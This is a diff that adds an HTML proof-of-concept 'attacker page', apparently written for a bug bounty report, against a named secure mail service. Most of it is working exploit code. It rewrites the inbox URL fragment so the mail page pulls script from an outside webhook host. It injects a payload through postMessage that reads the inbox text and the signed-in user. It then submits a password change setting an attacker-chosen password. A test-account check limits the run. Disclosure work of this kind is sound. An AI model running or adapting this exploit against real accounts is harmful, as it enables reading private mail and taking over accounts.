@@ -1,0 +1,49 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><meta name="viewport" content="width=device-width"><title>PoC 5852: attacker page</title>
+<body style="font:17px sans-serif;max-width:54em;margin:1em auto;padding:0 1em">
+<h2>PoC: another website runs its code in the secure mail inbox</h2>
+<p>Security test for the Early Warning bug bounty program. This page is on another origin: <b id="o"></b></p>
+<p>Your own test account (the code stops for any other account): <input id="a" size="45" value="xenoids+ew-q2335@wearehackerone.com"></p>
+<p>Password the attacker wants to set: <input id="n" size="25" value="Attacker5852!pw1"></p>
+<p><button id="b1">1. Open the secure mail inbox</button> <button id="b2">2. Change the part after #, twice</button> <button id="c">Control: only the second change</button></p>
+<p>Or, on a phone: <button id="one">One press: 1 and 2 together</button> (2 follows after <input id="s" size="2" value="6"> seconds)</p>
+<p>Then tap Refresh in the inbox.</p>
+<pre id="l" style="white-space:pre-wrap"></pre>
+<h3>Received from the secure mail window (shown here only, sent nowhere):</h3>
+<pre id="r" style="font-size:15px;white-space:pre-wrap">nothing yet</pre>
+<script id="payload" type="text/plain">alert(document.domain);(async function(){
+var R=location.origin+"/securereader/",s={origin:location.origin,signedInAs:"",inboxText:"",newPasswordSetByAttacker:"",log:[]};
+function send(){opener.postMessage(s,"*")}
+async function req(p,o){var r=await fetch(R+p,o?{method:"POST",body:new URLSearchParams(o)}:{}),h=await r.text();s.log.push((o?"POST ":"GET ")+p+" = "+r.status+" "+r.url);send();return new DOMParser().parseFromString(h,"text/html")}
+function hidden(f){var o={};f.querySelectorAll("input[type=hidden]").forEach(function(e){o[e.name]=e.value});return o}
+try{
+ var d=await req("inbox.jsf"),f=d.querySelector('form[action*="inbox.jsf"]'),c=f.querySelector('input[type=submit][value="Continue"][name*="j_idt"]'),o=hidden(f),u=d.querySelector('[id^="authUser"]');
+ s.signedInAs=u?u.textContent.trim():"nobody";d.querySelectorAll("script,style").forEach(function(e){e.remove()});
+ s.inboxText=d.body.textContent.replace(/\s+/g," ").trim();send();
+ if(s.signedInAs!==TARGET){s.log.push("not the test account, stopped");return send()}
+ o[c.name]="Continue";d=await req("inbox.jsf",o);
+ var p=d.querySelectorAll("input[type=password]");f=p[0].form;o=hidden(f);p.forEach(function(e){o[e.name]=NEWPW});
+ s.log.push("password fields in the form: "+[].map.call(p,function(e){return e.name}).join(", "));
+ var b=p[0].name.split(":")[0]+":continueButton";o[b]=b;o.init="true";
+ d=await req("changepwd.jsf",o);u=d.querySelector('[id^="authUser"]');
+ if(u){s.newPasswordSetByAttacker=NEWPW;s.log.push("page after the change: inbox of "+u.textContent.trim())}else s.log.push("no inbox after the change");
+}catch(e){s.log.push(""+e)}
+send()})()</script>
+<script>
+var H=new URLSearchParams(location.hash.slice(1)).get('h')||'379d2298-1432-48ae-9641-7da8e1edbc41.webhook.site',P=new URLSearchParams(location.hash.slice(1)).get('p')||'inbox.jsf';
+var M='https://securemail.earlywarning.com',U=M+'/securereader/'+P,B=U+'#\\\\'+H+'\\*',w;
+// a worker's timer also keeps time while this tab is in the background
+var W=new Worker(URL.createObjectURL(new Blob(['onmessage=function(e){setTimeout(function(){postMessage(e.data[0])},e.data[1])}']))),J={};
+function later(f,ms){var i=Math.random();J[i]=f;W.postMessage([i,ms])} W.onmessage=function(e){J[e.data]()};
+function log(t){l.textContent+=new Date().toISOString().slice(11,19)+' '+t+'\n'}
+o.textContent=location.origin;
+function open1(){w=window.open(U,'mail');log('opened '+U)}
+function second(){w.location=B;log('second change: '+B)}
+function attack(){var A=U+'#/securereader/q7zk404'+Date.now();w.location=A;log('first change: '+A);later(second,40)}
+b1.onclick=open1;b2.onclick=attack;c.onclick=second;
+one.onclick=function(){open1();later(attack,s.value*1000)};
+// the reply of the receiving server says "ready" from inside the secure mail page and gets its code from here
+addEventListener('message',function(e){if(e.origin!==M)return;
+ if(e.data==='ready'){log('code is running in '+e.origin);e.source.postMessage('var TARGET='+JSON.stringify(a.value.trim())+',NEWPW='+JSON.stringify(n.value)+';'+payload.textContent,M);return}
+ r.textContent='sender origin: '+e.origin+'\n'+JSON.stringify(e.data,null,2)});
+</script>
